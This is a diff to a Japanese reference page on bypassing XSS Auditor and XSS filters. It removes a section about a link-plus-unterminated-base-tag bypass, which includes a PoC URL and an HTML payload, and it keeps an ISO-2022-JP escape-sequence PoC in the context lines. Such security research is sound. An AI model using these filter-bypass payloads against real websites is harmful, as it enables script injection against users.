@@ -24,7 +24,6 @@ XSS Auditor、XSSフィルターのバイパスについてまとめたページ
       - [Flashの利用](#flashの利用)
       - [相対URLでロードしているスクリプトの利用](#相対urlでロードしているスクリプトの利用)
     - [ISO-2022-JPのエスケープシーケンスの利用](#iso-2022-jpのエスケープシーケンスの利用)
-    - [リンクと半端なbaseタグの利用](#リンクと半端なbaseタグの利用)
     - [同一ドメインのリソースの利用](#同一ドメインのリソースの利用)
       - [パスにXSSがあるケース(Chromeのみ)](#パスにxssがあるケースchromeのみ)
       - [ファイルのアップロード機能](#ファイルのアップロード機能)
@@ -271,22 +270,6 @@ PoC:
 * [https://vulnerabledoma.in/bypass/text?q=%3Cmeta%20charset=iso-2022-jp%3E%3Cscript%3Ealert(1)%1B$@%0D%3C/script%3E](https://tinyurl.com/lfks6v6)
 ```html
 <meta charset=iso-2022-jp><script>alert(1)[0x1B]$@[0x0A]</script>
-```
-
-### リンクと半端なbaseタグの利用
-攻撃可能条件:
-1. 任意のタグが書けるXSSがある
-2. 直後に空白文字がある
-3. それ以降に`'"`がある
-
-参考URL:
-* https://bugs.chromium.org/p/chromium/issues/detail?id=719962
-
-PoC:
-
-https://vulnerabledoma.in/bypass/text?type=4&q=%3Ca%20href=/**/alert(1)%3EXSS%3C/a%3E%3Cbase%20href=%22javascript:\
-```html
-<div> <a href=/**/alert(1)>XSS</a><base href="javascript:\ </div><div id="x"></div>
 ```
 ### 同一ドメインのリソースの利用
 XSS Auditorはクエリを持たない同一ドメインのリソースのロードを遮断しない。同一ドメインに攻撃に必要なリソースを配置できた場合、いくつかのケースでバイパスが可能になる。
